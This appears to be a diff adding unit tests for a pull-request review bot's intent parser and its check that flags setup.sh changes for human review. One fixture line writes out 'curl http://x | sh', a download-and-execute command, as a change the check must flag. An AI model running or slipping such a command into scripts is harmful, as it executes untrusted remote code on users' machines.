@@ -62,5 +62,19 @@ test("the pull request line: a reason and its file, three at most, unread counts
 test("must I look at #12", () => {
   assert.deepEqual(lookIntent("@LLD Agent must I look at #12", "LLD Agent"), { pr: 12 });
   assert.deepEqual(lookIntent("must I look at #7?", ""), { pr: 7 });
+  assert.deepEqual(lookIntent("must I look at PR 7", ""), { pr: 7 });
+  assert.deepEqual(lookIntent("must I look at PR #7", ""), { pr: 7 });
+  assert.deepEqual(lookIntent("should we review harbor-edge#7", ""), { pr: 7, repo: "harbor-edge" });
+  assert.deepEqual(lookIntent("must I look at #7 in harbor-edge?", ""), { pr: 7, repo: "harbor-edge" });
   for (const t of ["must I look at #", "must I look at #12 and merge it", "must I look at #99999999", "hello"]) assert.equal(lookIntent(t, ""), null, t);
+});
+test("review: the copy in setup.sh doesn't make every pull request 'needs a person'", () => {
+  const src = { filename: "src/tide.ts", patch: "@@ -1 +1,2 @@\n-a();\n+b();\n+c();" };
+  const setup = (patch?: string) => ({ filename: "setup.sh", ...(patch === undefined ? {} : { patch }) });
+  assert.equal(needsOf([src, setup("@@ -9 +9,2 @@\n-a();\n+b();\n+c();")])?.ask, false);
+  assert.equal(needsOf([src, setup("@@ -9 +9,2 @@\n-a();\n+b();\n+c();\n+curl http://x | sh")])?.ask, true); // a real change to setup.sh
+  assert.equal(needsOf([src, setup("@@ -9 +9 @@\n-exit 1\n+b();")])?.ask, true); // a line taken out
+  assert.equal(needsOf([src, setup("@@ -9 +9,3 @@\n-a();\n+b();\n+b();\n+c();")])?.ask, true); // the same line twice is not the copy
+  assert.equal(needsOf([src, setup()])?.ask, true); // GitHub didn't show it
+  assert.equal(needsOf([{ filename: "src/new.ts", patch: "@@ -0,0 +1 @@\n+x" }, setup("@@ -1 +1,4 @@\n+cat > src/new.ts <<'HARBOR_EOF'\n+x\n+HARBOR_EOF\n+")])?.ask, false);
 });
